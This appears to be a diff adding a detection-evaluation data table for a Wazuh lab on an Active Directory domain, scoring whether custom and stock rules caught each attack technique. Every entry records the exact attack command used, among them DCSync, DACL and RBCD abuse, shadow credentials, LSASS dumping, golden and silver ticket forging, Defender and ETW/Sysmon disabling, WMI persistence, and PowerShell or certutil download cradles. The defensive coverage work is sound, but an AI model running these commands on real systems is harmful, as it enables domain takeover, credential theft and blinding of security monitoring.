+   why:"sc config modifies the service ImagePath via EID 4657 (Registry Value Modified). This event never ships from KINGSLANDING — 4657 is not enabled in the Windows Security audit policy on this DC. No rule can fire on an event that never arrives. Fix: enable 'Registry' audit in gpedit.msc → Advanced Audit Policy.",
+   desc:"CHAIN3c: Wazuh agent's own service repointed to cmd.exe — 4697/7045/4657/7040/100149/100195 all fired 0"},
+
+  // Phase 3 — PrivEsc
+  {phase:3,row:5,  label:"mal",mitre:"T1098",    name:"Added to Domain Admins",
+   telemetry:"EID 4728 ×1",   rule:"100140",lvl:14, verdict:"tp",  alerts:1,
+   tool:"Add-ADGroupMember / net group", cmd:"Add-ADGroupMember -Identity 'Domain Admins' -Members vagrant",
+   chain:"Chain 1", category:"Detected", defVerdict:"tp",
+   defNote:"Stock Wazuh has group-modification rule for 4728 — both catch it; custom adds lvl14 criticality",
+   why:"EID 4728 (member added to global security group) fires on Domain Admins add. Both stock and custom detect, but custom 100140 elevates it to lvl14 and correlates with subsequent 4672 (special privileges) for a complete alert chain.",
+   desc:"CRITICAL: vagrant added to Domain Admins — EID 4728, rule 100140 lvl14; both stock and custom detected"},
+
+  {phase:3,row:6,  label:"mal",mitre:"T1098",    name:"Password Reset",
+   telemetry:"EID 4724 ×3",   rule:"100121",lvl:12, verdict:"tp",  alerts:3,
+   tool:"Set-ADAccountPassword / net user", cmd:"Set-ADAccountPassword -Identity jon.snow -NewPassword (ConvertTo-SecureString 'P@ssw0rd!' -AsPlainText -Force)",
+   chain:"Chain 2", category:"Detected", defVerdict:"tp",
+   defNote:"Stock Wazuh has rule for EID 4724 password reset — both detect",
+   why:"EID 4724 (attempt to reset account password) fires on each targeted password reset. Rule 100121 is gated on specific account attributes to avoid false positives from normal password changes.",
+   desc:"Password reset on 3 target accounts (jon.snow, robb.stark, cersei.lannister) — EID 4724 ×3, rule 100121 lvl12"},
+
+  {phase:3,row:19, label:"mal",mitre:"T1136.002",name:"Machine Account Created",
+   telemetry:"EID 4741 ×1",   rule:"100264",lvl:10, verdict:"tp",  alerts:1,
+   tool:"Powermad / New-MachineAccount", cmd:"New-MachineAccount -MachineAccount EVILPC01 -Password $(ConvertTo-SecureString 'P@ssw0rd' -AsPlainText -Force)",
+   chain:"Chain 6", category:"Detected", defVerdict:"fn",
+   defNote:"EID 4741 not in default Windows Wazuh ruleset; custom 100264 adds machine-account tracking",
+   why:"EID 4741 fires when a computer account is created. Used here for RBCD abuse: attacker creates a machine account they control, then uses it as the RBCD delegate. Stock Wazuh has no EID 4741 rule; custom 100264 tracks it.",
+   desc:"Machine account EVILPC01$ created by vagrant for RBCD — EID 4741; stock Wazuh blind spot, custom 100264 detected"},
+
+  {phase:3,row:20, label:"mal",mitre:"T1098",    name:"userAccountControl Modified",
+   telemetry:"EID 4738 ×4",   rule:"100172",lvl:12, verdict:"tp",  alerts:5,
+   tool:"Set-ADUser / ldapmodify", cmd:"Set-ADUser svc_target -TrustedForDelegation $true",
+   chain:"Chain 6", category:"Detected", defVerdict:"tp",
+   defNote:"Stock has generic 4738 rule; custom 100172 specifically gates on DONT_REQ_PREAUTH/delegation flags",
+   why:"EID 4738 fires on user account changes. Stock detects generically. Custom 100172 specifically checks for the UAC delegation flags (TRUSTED_FOR_DELEGATION, DONT_REQ_PREAUTH) that enable Kerberoasting or unconstrained delegation.",
+   desc:"UAC modified on svc_target to enable delegation — EID 4738; custom 100172 specifically catches delegation flag changes"},
+
+  {phase:3,row:21, label:"mal",mitre:"T1098",    name:"Privileged Group (dir write)",
+   telemetry:"EID 5136 ×21",  rule:"100170",lvl:16, verdict:"tp",  alerts:1,
+   tool:"dacledit.py / ldapmodify", cmd:"dacledit.py -action write -rights FullControl -principal vagrant -target 'Domain Admins' Administrator",
+   chain:"Chain 2", category:"Detected", defVerdict:"fn",
+   defNote:"DS Object Change (5136) not in default Windows rules; needs custom SACL + rule 100170",
+   why:"EID 5136 (DS Object Changed) requires a System Access Control List (SACL) on the target object. Without a SACL, the event is never generated. Custom 100170 fires when privileged group membership changes via directory write. Requires provisioning SACLs on privileged groups.",
+   desc:"CRITICAL: privileged group membership modified via directory write — 5136 ×21; requires SACL provisioning"},
+
+  {phase:3,row:22, label:"mal",mitre:"T1098",    name:"GPO Modification",
+   telemetry:"EID 5136 ×9",   rule:"100170",lvl:16, verdict:"tp",  alerts:1,
+   tool:"PowerShell RSAT / Set-GPRegistryValue", cmd:"Set-GPRegistryValue -Name 'Default Domain Policy' -Key 'HKLM\\Software\\Policies' -ValueName Run -Value 'C:\\Temp\\payload.exe'",
+   chain:"Chain 3b", category:"Detected", defVerdict:"fn",
+   defNote:"5136 DS Object Change not in stock rules; GPO-specific pattern is custom",
+   why:"GPO modifications generate EID 5136. Rule 100170 fires but 100171 (the GPO-specific rule) was silent — wrong if_matched_sid chain. The domain-wide impact of a GPO change warrants the lvl16 criticality from 100170.",
+   desc:"GPO modified on KINGSLANDING — 5136 ×9; rule 100170 lvl16 fired but 100171 (GPO-specific) stayed silent"},
+
+  {phase:3,row:23, label:"mal",mitre:"T1098",    name:"Roastable User Create",
+   telemetry:"EID 4738 ×10",  rule:"100122",lvl:12, verdict:"tp",  alerts:10,
+   tool:"Set-ADUser / setspn.exe", cmd:"Set-ADUser svc_kerberoastable -ServicePrincipalNames @{Add='MSSQLSvc/fake.sevenkingdoms.local:1433'}",
+   chain:"Chain 7 (attempted)", category:"Detected", defVerdict:"fn",
+   defNote:"Stock 4738 rule fires generically; 100122 specifically gates on SPN attribute change",
+   why:"Setting a SPN on a user account makes it Kerberoastable (EID 4769 TGS-REQ possible). EID 4738 fires on the account change. Custom 100122 specifically matches 4738 events where the servicePrincipalName attribute was modified.",
+   desc:"SPN added to svc_kerberoastable via setspn — EID 4738 ×10; custom 100122 gates on SPN attribute specifically"},
+
+  // Phase 3 extras
+  {phase:3,row:54, label:"mal",mitre:"T1134.001",name:"RBCD Delegation Write",
+   telemetry:"EID 5136 ×1",    rule:"100174",lvl:13, verdict:"tp",  alerts:4,
+   tool:"rbcd.py (impacket)", cmd:"rbcd.py -delegate-from 'NORTH$' -delegate-to 'KINGSLANDING$' -action write sevenkingdoms.local/vagrant:[REDACTED]",
+   chain:"Chain 6", category:"Detected", defVerdict:"fn",
+   defNote:"5136 DS Object Change not in stock rules; custom 100174 specifically catches msDS-AllowedToActOnBehalfOfOtherIdentity write",
+   why:"RBCD writes the msDS-AllowedToActOnBehalfOfOtherIdentity attribute on KINGSLANDING$. This grants NORTH$ the right to impersonate any domain user to KINGSLANDING via S4U2Proxy. EID 5136 fires. Custom 100174 specifically keys on this attribute name.",
+   desc:"CHAIN6: rbcd.py wrote msDS-AllowedToActOnBehalfOfOtherIdentity on KINGSLANDING$ → S4U2Proxy compromise"},
+
+  {phase:3,row:55, label:"mal",mitre:"T1649",    name:"Shadow Credential on DC",
+   telemetry:"EID 5136 ×1",    rule:"100260",lvl:16, verdict:"tp",  alerts:2,
+   tool:"certipy shadow (Certipy-AD)", cmd:"certipy shadow add -username vagrant@sevenkingdoms.local -password [REDACTED] -account 'KINGSLANDING$'",
+   chain:"Chain 6", category:"Detected", defVerdict:"fn",
+   defNote:"msDS-KeyCredentialLink attribute change not in stock rules; custom 100260 catches DC-class shadow credential write at max severity",
+   why:"Shadow credentials write a crafted KeyCredential blob to msDS-KeyCredentialLink on the target machine account. This allows Certipy to authenticate as the DC via PKINIT without needing the NTLM hash. EID 5136 fires. Custom 100260 detects this at lvl16 (maximum).",
+   desc:"CHAIN6: certipy shadow → DC private key (KINGSLANDING.pfx) obtained — rule 100260 lvl16 CRITICAL"},
+
+  {phase:3,row:56, label:"mal",mitre:"T1222.001",name:"DACL DCSync Grant (domain NC)",
+   telemetry:"EID 5136 ×1",    rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"dacledit.py (impacket)", cmd:"dacledit.py -action write -rights DCSync -principal vagrant -target-dn 'DC=sevenkingdoms,DC=local' Administrator",
+   chain:"Chain 2 Path B", category:"Rule Defect", defVerdict:"fn",
+   defNote:"100267 objectDN filter only matches CN= group objects; DCSync write targets DC=sevenkingdoms,DC=local which matches nothing — 100267 has fired 0 times ever",
+   why:"BUG IN RULE 100267: The objectDN regex is CN=(Domain Admins|...) — it only matches group DN patterns. A DCSync grant writes to DC=sevenkingdoms,DC=local (the domain root NC), which starts with DC= not CN=. This gap means an attacker can grant themselves full DCSync rights completely silently. Rule 100120 also excludes nTSecurityDescriptor. Fix: add DC= prefix matching to 100267.",
+   desc:"CHAIN2 Path B: vagrant granted DS-Replication-Get-Changes + -All on domain NC — SILENT; 100267 objectDN regex too narrow"},
+
+  {phase:3,row:57, label:"mal",mitre:"T1098.001",name:"Key Admins Add (severity downgrade)",
+   telemetry:"EID 4728 ×1",    rule:"100141",lvl:7,  verdict:"fn",  alerts:1,
+   tool:"Add-ADGroupMember", cmd:"Add-ADGroupMember -Identity 'Key Admins' -Members vagrant",
+   chain:"Chain 2 Path A", category:"Rule Defect", defVerdict:"fp",
+   defNote:"100140 allowlist excludes Key Admins; 100141 (lvl7 generic) fires instead — DA-write primitive goes at severity 7, not 14",
+   why:"BUG IN RULE 100140: The privileged-group allowlist covers Domain Admins, Enterprise Admins, Schema Admins, Administrators, etc. — but NOT Key Admins. Key Admins holds WriteProperty on msDS-KeyCredentialLink over the Domain Controllers OU, granting shadow-credential write against every DC. Rule 100141 fires generically at lvl7 instead of the critical lvl14. Fix: add 'Key Admins' and 'Enterprise Key Admins' to the 100140 regex.",
+   desc:"CHAIN2 Path A: vagrant added to Key Admins (DC shadow-cred write) — fired lvl7 not lvl14; allowlist gap in 100140"},
+
+  {phase:3,row:58, label:"mal",mitre:"T1134.004",name:"AdminSDHolder ACL Write",
+   telemetry:"EID 5136 ×?",    rule:"100266",lvl:16, verdict:"tp",  alerts:3,
+   tool:"dacledit.py / Set-ACL", cmd:"dacledit.py -action write -rights FullControl -principal vagrant -target-dn 'CN=AdminSDHolder,CN=System,DC=sevenkingdoms,DC=local' Administrator",
+   chain:"Chain 6", category:"Detected", defVerdict:"fn",
+   defNote:"AdminSDHolder DS change not in stock rules; custom 100266 catches ACL modification on the AdminSDHolder container at max severity",
+   why:"AdminSDHolder is a template object — every hour SDProp propagates its ACL to all protected accounts (Domain Admins, etc.). Writing FullControl on AdminSDHolder gives persistent DA-equivalent access that survives all manual ACL cleanup. Rule 100266 catches writes to this specific container at maximum severity.",
+   desc:"CHAIN6: FullControl written to AdminSDHolder → survives SDProp cycle; rule 100266 lvl16 CRITICAL"},
+
+  // Phase 4 — Cred Access
+  {phase:4,row:10, label:"mal",mitre:"T1003.006",name:"DCSync DRSUAPI",
+   telemetry:"EID 4662 ×67",  rule:"100102",lvl:14, verdict:"tp",  alerts:43,
+   tool:"secretsdump.py (impacket)", cmd:"secretsdump.py -just-dc-user 'SEVENKINGDOMS/krbtgt' sevenkingdoms.local/Administrator:...@192.168.56.10",
+   chain:"Chain 1 Step 1", category:"Detected", defVerdict:"fn",
+   defNote:"EID 4662 (Directory Access) not in default Wazuh Windows rules; custom 100102 keys on replication GUIDs",
+   why:"DCSync abuses DRSUAPI to request password hashes directly from the DC's replication channel. EID 4662 fires for each object replicated. Custom rule 100102 matches the specific Directory Access GUIDs (DS-Replication-Get-Changes). Key finding: vagrant inherits replication rights via BUILTIN\\Administrators — DCSync works without being a Domain Admin.",
+   desc:"Chain 1 Step 1: secretsdump extracted krbtgt AES256 — EID 4662 ×67, rule 100102 lvl14 detected"},
+
+  {phase:4,row:11, label:"mal",mitre:"T1558.004",name:"AS-REP Roasting",
+   telemetry:"EID 4768 ×22",  rule:"100103",lvl:12, verdict:"tp",  alerts:1,
+   tool:"GetNPUsers.py (impacket)", cmd:"GetNPUsers.py sevenkingdoms.local/ -usersfile users.txt -format hashcat -no-pass",
+   chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
+   defNote:"4768 without pre-auth pattern is custom; stock has no AS-REP specific rule",
+   why:"AS-REP roasting targets accounts with DONT_REQ_PREAUTH set. The TGT is returned without authentication, making it offline-crackable. EID 4768 fires for each AS-REQ. Custom 100103 detects the DONT_REQ_PREAUTH flag in the response options.",
+   desc:"AS-REP roast — 22 TGT requests, DONT_REQ_PREAUTH accounts identified; rule 100103 lvl12 fired"},
+
+  {phase:4,row:12, label:"mal",mitre:"T1558.003",name:"Kerberoast SPN (AES)",
+   telemetry:"EID 4769 ×45",  rule:"100101",lvl:13, verdict:"fn",  alerts:0,
+   tool:"GetUserSPNs.py (impacket)", cmd:"GetUserSPNs.py sevenkingdoms.local/vagrant:[REDACTED] -request -outputfile hashes.txt",
+   chain:"Chain 7 (blocked)", category:"Rule Defect", defVerdict:"fn",
+   defNote:"Default has no Kerberoast rule; custom 100101 is RC4-only and also misses AES tickets",
+   why:"BUG IN RULE 100101: The rule matches 4769 events where TicketEncryptionType=0x17 (RC4). This lab enforces AES-only Kerberos (no RC4), so all tickets use EncType=0x12 (AES256). The rule never fires. Additionally, all SPNs belong to machine accounts with 120-char random passwords — offline cracking is infeasible anyway. This chain is a dead end (documented in Chain 7).",
+   desc:"Kerberoast attempted — KDC enforces AES-only; rule 100101 is RC4-only; both dead ends"},
+
+  {phase:4,row:25, label:"mal",mitre:"T1003.001",name:"LSASS Memory Access",
+   telemetry:"Sysmon 10 ×3491",rule:"100197",lvl:16,verdict:"tp",  alerts:20,
+   tool:"procdump.exe / pypykatz / Invoke-Mimikatz", cmd:"procdump.exe -accepteula -ma lsass.exe lsass.dmp",
+   chain:"Chain 6", category:"Detected", defVerdict:"fn",
+   defNote:"Sysmon 10 generic process-access events not in stock rules; custom 100197 filters for LSASS target specifically",
+   why:"Sysmon EID 10 fires on every OpenProcess call, generating 3491 events in this window. Custom 100197 filters specifically for accesses targeting lsass.exe. Additionally, backstop rule 100110 fires on any LSASS target image — 50/50 access masks detected. AMSI blocked some credential scripts before execution.",
+   desc:"CRITICAL: LSASS access — procdump dump + pypykatz; Sysmon 10 ×3491; rule 100197 lvl16 + 100110 backstop"},
+
+  {phase:4,row:33, label:"mal",mitre:"T1003",    name:"PS Credential Tooling",
+   telemetry:"EID 4104 ×329", rule:"100314",lvl:14, verdict:"tp",  alerts:3,
+   tool:"PowerShell (Invoke-Mimikatz / Invoke-Kerberoast)", cmd:"IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.3/Invoke-Kerberoast.ps1'); Invoke-Kerberoast",
+   chain:"Chain 1", category:"Detected", defVerdict:"fn",
+   defNote:"Script block logging (4104) not enabled by default on most Windows builds; no stock rule",
+   why:"Script block logging (EID 4104) captures each PowerShell script block before execution, even when obfuscated. Requires enabling via GPO (HKLM\\...\\PowerShell\\ScriptBlockLogging). Custom 100314 matches credential-theft tool signatures in the script block content.",
+   desc:"PS credential tooling in script block — IEX + Invoke-Kerberoast; EID 4104 ×329; rule 100314 lvl14"},
+
+  {phase:4,row:59, label:"mal",mitre:"T1558.002",name:"Silver Ticket (CIFS, no KDC contact)",
+   telemetry:"none — offline",  rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"ticketer.py (impacket)", cmd:"ticketer.py -nthash <DC_machine_NTLM> -spn cifs/kingslanding.sevenkingdoms.local -domain-sid S-1-5-21-... -groups 512 Administrator",
+   chain:"Chain 1 Step 4", category:"No Coverage", defVerdict:"fn",
+   defNote:"Silver ticket is offline crypto; no AS-REQ/TGS-REQ to DC; no EID 4769; no event of any kind; this is the single quietest technique in the engagement",
+   why:"Silver ticket forges a TGS (service ticket) locally using the target service's NTLM hash. No KDC contact is required — the forged ticket is presented directly to the target service. Zero events are generated anywhere. The only evidence is on the target host (login events), but those show a seemingly legitimate session. This is the single most silent technique in the engagement.",
+   desc:"CHAIN1 Step 4: forged CIFS ticket → SMB access to ADMIN$/C$/NETLOGON — zero events on DC or manager; most silent technique"},
+
+  // Phase 5 — Defense Evasion
+  {phase:5,row:13, label:"mal",mitre:"T1070.001",name:"Security Log Cleared",
+   telemetry:"EID 1102 ×1",   rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"wevtutil.exe / Clear-EventLog", cmd:"wevtutil cl Security",
+   chain:"Chain 4", category:"No Coverage", defVerdict:"tp",
+   defNote:"Stock Wazuh has win_audit_log_cleared for 1102 — DEFAULT catches this, but expected_rules=none in tests.csv scores it FN for custom",
+   why:"GROUND-TRUTH GAP: EID 1102 (Security Log Cleared) is detected by default Wazuh rule win_audit_log_cleared. The expected_rules column in tests.csv was left as 'none', so wazuh_eval.py scores this as FN even though an alert fired. This is a data quality issue, not a detection failure. Stock Wazuh catches this; custom ruleset also has 100400 for it.",
+   desc:"Security log cleared (EID 1102) — stock Wazuh detects it; tests.csv expected_rules=none causes incorrect FN scoring"},
+
+  {phase:5,row:50, label:"mal",mitre:"T1562.006",name:"ETW Patching (ntdll)",
+   telemetry:"Sysmon 10 ×1",  rule:"100198",lvl:13, verdict:"tp",  alerts:2,
+   tool:"C# P/Invoke (custom)", cmd:"VirtualProtect(EtwEventWrite, 1, PAGE_EXECUTE_READWRITE); Marshal.WriteByte(fn, 0xC3); // RET",
+   chain:"ETW Surface A", category:"Detected", defVerdict:"fn",
+   defNote:"ntdll.dll EtwEventWrite patch via OpenProcess+WriteProcessMemory; no default rule; custom 100198 keys on RWX ntdll access",
+   why:"Patching EtwEventWrite in ntdll.dll with a RET instruction suppresses that process's own ETW writes. However: Sysmon events originate in SysmonDrv (kernel), 4104 is emitted by the PS engine, Security events by lsass — none use the patched ntdll. The detectable artifact is VirtualProtect on ntdll code, caught by Sysmon EID 10 (ProcessAccess). Custom 100198 specifically matches RWX permissions on ntdll.dll image sections.",
+   desc:"ETW patch: EtwEventWrite → RET via VirtualProtect; Sysmon 10 on ntdll; custom 100198 caught it; Sysmon/4104 unaffected"},
+
+  {phase:5,row:14, label:"mal",mitre:"T1562.001",name:"Defender Disabled",
+   telemetry:"EID 5001 ×1",   rule:"100316",lvl:10, verdict:"tp",  alerts:5,
+   tool:"PowerShell / Set-MpPreference", cmd:"Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true",
+   chain:"Chain 4", category:"Detected", defVerdict:"fn",
+   defNote:"EID 5001 (Defender state change) not in stock Wazuh rules; custom 100316 specific",
+   why:"TamperProtected=False on this DC allowed Defender to be disabled. EID 5001 fires when Defender protection state changes. Custom rule 100316 catches this; no equivalent in stock Wazuh Windows rules. NOTE: TamperProtection enabled would block this in production.",
+   desc:"Defender real-time protection disabled — EID 5001; custom 100316 detected; TamperProtection=False made this possible"},
+
+  {phase:5,row:15, label:"mal",mitre:"T1562.002",name:"Audit Policy Tampered",
+   telemetry:"EID 4719 ×2",   rule:"100143",lvl:12, verdict:"tp",  alerts:2,
+   tool:"auditpol.exe / Set-SystemAuditPolicy", cmd:"auditpol /set /category:'Logon/Logoff' /failure:disable",
+   chain:"Chain 4", category:"Detected", defVerdict:"tp",
+   defNote:"Stock Wazuh has rule for EID 4719 audit policy change — both detect",
+   why:"EID 4719 fires whenever the System Audit Policy changes. Disabling failure auditing for Logon/Logoff would suppress 4625 events, blinding spray detection. Both stock and custom detect EID 4719; custom 100143 adds correlation with 4719 patterns that indicate evasion intent.",
+   desc:"Audit policy tampered — Logon failure auditing disabled via auditpol.exe; EID 4719 ×2; both stock and custom detected"},
+
+  {phase:5,row:27, label:"mal",mitre:"T1070.006",name:"Timestomping",
+   telemetry:"Sysmon 2 ×15",  rule:"100218",lvl:11, verdict:"tp",  alerts:13,
+   tool:"PowerShell / [System.IO.File]::SetCreationTime", cmd:"[System.IO.File]::SetCreationTime('C:\\Temp\\payload.exe', '2020-01-01 12:00:00')",
+   chain:"Chain 4", category:"Detected", defVerdict:"fn",
+   defNote:"Sysmon 2 (file time change) not in stock Wazuh rules; custom 100218 catches it",
+   why:"Timestomping modifies a file's creation/modification timestamps to blend in with legitimate system files. Sysmon EID 2 (FileCreateTime) captures the original and new timestamps. Custom 100218 fires on suspicious backdating. No stock Wazuh rule covers EID 2.",
+   desc:"File timestamps altered on 15 files — Sysmon EID 2; custom 100218 lvl11; benign WazuhSvc restart also fires this (FP risk)"},
+
+  {phase:5,row:28, label:"mal",mitre:"T1036.005",name:"Teams Updater Masquerade",
+   telemetry:"full_log ×113", rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"cmd.exe renamed Update.exe (MS-signed)", cmd:"copy C:\\Windows\\System32\\cmd.exe '%LOCALAPPDATA%\\Microsoft\\Teams\\Update.exe'",
+   chain:"ETW Surface B", category:"No Coverage", defVerdict:"fn",
+   defNote:"Microsoft-signed binary; no hash/PE rule possible without allow-list; gap in both",
+   why:"cmd.exe was copied and renamed to Update.exe (a legitimate Teams update path). The binary is Microsoft-signed, so hash-based detection fails. No allow-list rule exists. This generated 113 full_log events but no structured alert. Would require a strict signed-binary allow-list or parent-process chain rule to detect. Categorized as a coverage gap by design.",
+   desc:"MS-signed cmd.exe as Update.exe — 113 full_log events, 0 alerts; needs binary allow-list to detect"},
+
+  {phase:5,row:29, label:"mal",mitre:"T1036.005",name:"Vendor Masquerade LOLBAS",
+   telemetry:"EID 4688 ×?",   rule:"100151",lvl:10, verdict:"tp",  alerts:13,
+   tool:"mshta.exe + certutil.exe (LOLBins)", cmd:"mshta.exe http://192.168.56.3/evil.hta && certutil.exe -urlcache -split -f http://192.168.56.3/payload.exe C:\\Temp\\payload.exe",
+   chain:"Chain 6", category:"Detected", defVerdict:"fn",
+   defNote:"mshta + certutil chain is custom-rule detection; no stock LOLBAS coverage",
+   why:"LOLBAS (Living Off the Land Binaries) abuse legitimate Windows executables for malicious purposes. mshta.exe loads HTA files, certutil.exe can download files. Both are Microsoft-signed. Custom 100151 fires on process creations matching known LOLBin patterns with network activity.",
+   desc:"mshta + certutil LOLBin chain — custom 100151 detected; certutil -urlcache also blocked by Defender on this host"},
+
+  {phase:5,row:16, label:"mal",mitre:"T1059.001",name:"Encoded Hidden PowerShell",
+   telemetry:"EID 4104 ×451", rule:"100187",lvl:11, verdict:"tp",  alerts:3,
+   tool:"PowerShell -EncodedCommand", cmd:"powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgA...(base64)",
+   chain:"Chain 1", category:"Detected", defVerdict:"fn",
+   defNote:"4104 ScriptBlock logging requires GPO; no stock Wazuh rule; custom 100187 matches encoded patterns",
+   why:"The -EncodedCommand flag passes base64-encoded commands, bypassing simple keyword detection. ScriptBlock logging (EID 4104) captures the decoded content before execution. Custom 100187 matches the -Enc / -EncodedCommand invocation patterns in EID 4688 and the decoded content in EID 4104.",
+   desc:"PowerShell -EncodedCommand: 451 script blocks, 3 alerts; EID 4104 decodes the base64 for rule matching"},
+
+  {phase:5,row:32, label:"mal",mitre:"T1059.001",name:"PS Download Cradle",
+   telemetry:"EID 4104 ×372", rule:"100313",lvl:11, verdict:"tp",  alerts:7,
+   tool:"PowerShell IEX / Net.WebClient", cmd:"IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.3/payload.ps1')",
+   chain:"Chain 1", category:"Detected", defVerdict:"fn",
+   defNote:"IEX / Invoke-Expression in script block — custom 100313; no stock rule",
+   why:"IEX (Invoke-Expression) with DownloadString creates an in-memory execution chain: HTTP download → string → execute — no file on disk. Script block logging (EID 4104) captures the full text. Custom 100313 matches IEX + net.WebClient / Invoke-RestMethod patterns.",
+   desc:"PS in-memory download cradle — IEX+DownloadString; EID 4104 ×372; rule 100313 lvl11; no disk artifact"},
+
+  {phase:5,row:31, label:"mal",mitre:"T1572",    name:"Reverse SSH Tunnel",
+   telemetry:"EID 4688 ×5",   rule:"100390",lvl:15, verdict:"fn",  alerts:0,
+   tool:"ssh.exe (OpenSSH built-in)", cmd:"ssh -N -D 1080 user@192.168.56.3  # SOCKS proxy",
+   chain:"Post-Chain", category:"Rule Defect", defVerdict:"fn",
+   defNote:"SSH.exe invocation not in stock rules; custom 100390 regex also missed -N -D tunnel shape",
+   why:"BUG IN RULE 100390: The regex matches ssh flags -L (local forward) and -R (remote forward) but not -N -D (no-command + SOCKS proxy). The command was captured in EID 4688. Fix: extend the regex to match -D (dynamic/SOCKS) and -N (no remote command) flag combinations.",
+   desc:"PARTIAL: reverse SSH SOCKS tunnel — EID 4688 ×5; 100390 missed the -N -D flags; regex gap"},
+
+  {phase:5,row:60, label:"mal",mitre:"T1562.006",name:"ETW Session Kill (logman stop)",
+   telemetry:"EID 4688 ×14",   rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"logman.exe (built-in)", cmd:"logman stop 'SYSMON TRACE' -ets && logman stop SysmonDnsEtwSession -ets",
+   chain:"ETW Surface E", category:"No Coverage", defVerdict:"fn",
+   defNote:"logman.exe telemetry present in archives (14 events), zero alerts — RULE_MISS; no rule watches logman targeting ETW/Sysmon sessions",
+   why:"logman.exe stops ETW consumer sessions. SYSMON TRACE and SysmonDnsEtwSession both stopped successfully (EID 22 dropped after the DNS session stop). The binary's execution was captured (14 EID 4688 events) but no rule exists matching logman.exe targeting security-relevant ETW sessions. Stopping the consumer session does NOT affect kernel-path Sysmon events. Fix requires rule: logman.exe + (-stop|-delete) targeting known security sessions.",
+   desc:"RULE_MISS: logman.exe stopped SysmonDnsEtwSession → EID 22 dropped; 14 EID 4688 events, 0 alerts"},
+
+  {phase:5,row:61, label:"mal",mitre:"T1562.006",name:"ETW Channel Disable (wevtutil)",
+   telemetry:"EID 4688 ×2",    rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"wevtutil.exe (built-in)", cmd:"wevtutil sl Microsoft-Windows-Sysmon/Operational /e:false",
+   chain:"ETW Surface E", category:"No Coverage", defVerdict:"fn",
+   defNote:"wevtutil.exe present in archives (2 events), zero alerts — RULE_MISS; disabling Sysmon/Defender channel blocks new writes permanently",
+   why:"wevtutil sl /e:false disables the event channel, permanently blocking new event writes until re-enabled. The WMI Autologger registry key was also set (Start=0) so the channel stays disabled after reboot. Only 2 EID 4688 events captured, 0 alerts. No rule watches wevtutil targeting Sysmon/Defender channels. This is a persistent blind spot: once executed, the channel stays disabled.",
+   desc:"RULE_MISS: wevtutil disabled Sysmon/Operational channel; WMI Autologger Start=0 persists to reboot; 2 events, 0 alerts"},
+
+  {phase:5,row:62, label:"mal",mitre:"T1546.003",name:"WMI Event Subscription Persistence",
+   telemetry:"Sysmon 19+20+21 ×2 each", rule:"none",lvl:0, verdict:"fn", alerts:0,
+   tool:"PowerShell WMI cmdlets", cmd:"$filter=Set-WmiInstance -Class __EventFilter -Namespace root/subscription -Arguments @{Name='Upd';EventNameSpace='root/cimv2';QueryLanguage='WQL';Query='SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA Win32_LocalTime'};$consumer=Set-WmiInstance -Class CommandLineEventConsumer...",
+   chain:"ETW Surface E", category:"No Coverage", defVerdict:"fn",
+   defNote:"Sysmon EIDs 19/20/21 (WMI filter, consumer, binding) all present in archives — complete telemetry, zero detection; no rules written for any WMI subscription EID",
+   why:"WMI event subscriptions persist across reboots and execute arbitrary commands when triggered. Sysmon records EID 19 (__EventFilter), EID 20 (EventConsumer), and EID 21 (__FilterToConsumerBinding). All three fired ×2 each — perfect telemetry. Zero alerts. No rules exist for any WMI subscription EID. This is a critical gap: full persistence mechanism with complete telemetry and no detection.",
+   desc:"WMI persistence: EID 19+20+21 all present — complete telemetry, 0 rules, 0 alerts; highest-impact unwritten rule gap"},
+
+  // Phase 6 — ADCS
+  {phase:6,row:46, label:"mal",mitre:"T1552.004",name:"ADCS CA Private Key Export",
+   telemetry:"EID 5059×4 5061×2 5058×2",rule:"100560",lvl:15,verdict:"tp",alerts:8,
+   tool:"certutil.exe -backupKey (Windows-native)", cmd:"certutil -backupKey -f -p 'backup_password' C:\\Temp\\cabackup",
+   chain:"Chain 6", category:"Detected", defVerdict:"fn",
+   defNote:"EIDs 5058/5059/5061 (CNG key ops) not in stock rules; custom 100560 specifically gates on non-service access",
+   why:"certutil -backupKey exports the CA's private key protected by a backup password. This generates CNG Key Operation events (EID 5058/5059/5061). Custom 100560 fires when these CNG events are generated by a non-service principal (not CertSvc). No stock Wazuh rule covers these CNG event IDs.",
+   desc:"CRITICAL: CA private key exported via certutil -backupKey — EID 5058/5059/5061; rule 100560 lvl15 detected"},
+
+  {phase:6,row:47, label:"excl",mitre:"T1649",   name:"ESC7 ManageCA Grant",
+   telemetry:"5136 ×0 (no SACL)",rule:"100563",lvl:0,verdict:"excl",alerts:0,
+   tool:"certipy ca / dacledit.py", cmd:"certipy ca -add-officer vagrant -ca 'sevenkingdoms-CA' -username vagrant@sevenkingdoms.local -password [REDACTED]",
+   chain:"Chain 7 (blocked)", category:"Excluded", defVerdict:"excl",
+   defNote:"EXCLUDED in both: CA object has no object-level SACL; EID 5136 never fires for PKI containers",
+   why:"ESC7 abuses ManageCA/ManageCertificates rights to grant certificate issuance without approval. The CA object (CN=sevenkingdoms-CA,CN=Certification Authorities,...) has NO object-level SACL configured. Without a SACL, Windows never generates EID 5136 for modifications to PKI container objects. This is a configuration prerequisite gap — no SACL means no telemetry means no detection possible.",
+   desc:"EXCLUDED: ESC7 attempted but CA object has no SACL; 5136 never emitted for PKI containers; prerequisite not met"},
+
+  {phase:6,row:48, label:"mal",mitre:"T1558.001",name:"Golden Ticket Forged Logon",
+   telemetry:"EID 4624 type-3",rule:"100394",lvl:10, verdict:"tp",  alerts:5,
+   tool:"ticketer.py (impacket)", cmd:"ticketer.py -aesKey [REDACTED-KRBTGT-AES256] -domain-sid S-1-5-21-[REDACTED] -domain sevenkingdoms.local -groups 512,513,518,519,520 -user-id 500 -duration 600 Administrator",
+   chain:"Chain 1 Step 2-3", category:"Detected", defVerdict:"fn",
